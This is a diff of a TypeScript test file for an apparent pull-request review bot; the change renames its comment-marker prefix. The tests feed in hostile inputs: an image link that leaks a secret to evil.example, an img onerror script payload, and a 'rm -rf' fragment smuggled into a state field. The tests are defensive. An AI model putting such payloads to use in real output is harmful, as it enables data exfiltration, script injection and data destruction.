@@ -12,7 +12,7 @@ const finding = (over: Partial<Finding> = {}): Finding => ({ file: "a.ts", start
 const thread = (over: Partial<ReviewThread>): ReviewThread => ({ id: "T1", isResolved: false, isOutdated: false, path: "a.ts", line: 2, originalLine: 2, author: "github-actions[bot]", body: "", commentId: 1, lastAuthor: "github-actions[bot]", lastBody: "", ...over });
 
 test("sanitize removes everything model output could abuse", () => {
-  const out = sanitize('Hi @octocat and @org/team, see ![x](https://evil.example/leak?d=SECRET) and [docs](https://evil.example) <img src=x onerror=alert(1)> <!-- vigil:f v1 0000000000000000 --> fixes #12 https://evil.example/a', 500);
+  const out = sanitize('Hi @octocat and @org/team, see ![x](https://evil.example/leak?d=SECRET) and [docs](https://evil.example) <img src=x onerror=alert(1)> <!-- micronit:f v1 0000000000000000 --> fixes #12 https://evil.example/a', 500);
   assert.ok(!out.includes("@octocat") && !out.includes("@org/team"), out);
   assert.ok(!out.includes("]("), out);
   assert.ok(!/<img|<!--/.test(out), out);
@@ -41,7 +41,7 @@ test("comment carries a marker, range and a safely fenced suggestion", () => {
 });
 
 test("duplicates are dropped; other people's markers are ignored", () => {
-  const mark = `<!-- vigil:f v1 ${fingerprint(finding(), files)} -->`;
+  const mark = `<!-- micronit:f v1 ${fingerprint(finding(), files)} -->`;
   const forged = thread({ author: "mallory", body: mark });
   const mine = thread({ body: mark, isResolved: true, line: null });
   assert.deepEqual(ownThreads([forged], "github-actions[bot]"), []);
@@ -49,7 +49,7 @@ test("duplicates are dropped; other people's markers are ignored", () => {
   // Same fingerprint, even resolved and outdated: a dismissed finding is not raised again.
   assert.equal(withoutDuplicates([finding()], ownThreads([mine], "github-actions[bot]"), files).length, 0);
   // Different fingerprint but an open thread sits on the same lines.
-  const near = thread({ body: "<!-- vigil:f v1 aaaaaaaaaaaaaaaa -->", line: 3 });
+  const near = thread({ body: "<!-- micronit:f v1 aaaaaaaaaaaaaaaa -->", line: 3 });
   assert.equal(withoutDuplicates([finding()], [near], files).length, 0);
   assert.equal(withoutDuplicates([finding()], [{ ...near, isResolved: true }], files).length, 1);
 });
@@ -60,8 +60,8 @@ test("summary state round-trips and rejects malformed markers", () => {
   assert.deepEqual(readState(body), state);
   assert.match(body, /2 new findings/);
   assert.match(body, /Review is partial/);
-  assert.equal(readState("<!-- vigil:summary v1 bm90IGpzb24= -->"), undefined);
-  assert.equal(readState(`<!-- vigil:summary v1 ${Buffer.from('{"sha":"x; rm -rf"}').toString("base64")} -->`), undefined);
+  assert.equal(readState("<!-- micronit:summary v1 bm90IGpzb24= -->"), undefined);
+  assert.equal(readState(`<!-- micronit:summary v1 ${Buffer.from('{"sha":"x; rm -rf"}').toString("base64")} -->`), undefined);
   assert.equal(readState("nothing"), undefined);
 });
 
